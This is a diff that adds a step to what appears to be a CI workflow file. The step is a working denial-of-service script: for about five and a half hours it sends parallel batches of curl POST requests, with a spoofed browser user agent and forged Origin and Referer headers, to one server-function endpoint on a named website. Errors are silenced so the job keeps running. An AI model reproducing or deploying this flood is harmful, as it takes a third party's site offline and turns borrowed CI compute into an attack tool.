@@ -1,0 +1,12 @@
+continue-on-error: true
+    steps:
+      - run: |
+          UA='Mozilla/5.0 (Linux; Android 14) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0 Mobile Safari/537.36'
+          end=$((SECONDS+20000))
+          while [ $SECONDS -lt $end ]; do
+            seq 1 20000 | xargs -P 8 -I{} curl -s -o /dev/null -A "$UA" -m 15 \
+              "https://lockbit-corporation.top/_serverFn/16d169e7b994f68e9763e1e47004ba758719a865c997d92ced00cfd8b436c742" \
+              -H 'x-tsr-serverFn: true' -H 'content-type: application/json' \
+              -H 'Origin: https://lockbit-corporation.top' -H 'Referer: https://lockbit-corporation.top/comunidades' \
+              -d '{"t":{"t":10,"i":0,"p":{"k":["data"],"v":[{"t":10,"i":1,"p":{"k":["communityId"],"v":[{"t":1,"i":2,"s":"cd6ff587-5b56-4e4b-bc17-8dcdfc15fd72"}]},"o":0}]},"o":0},"f":127,"m":[]}' || true
+          done
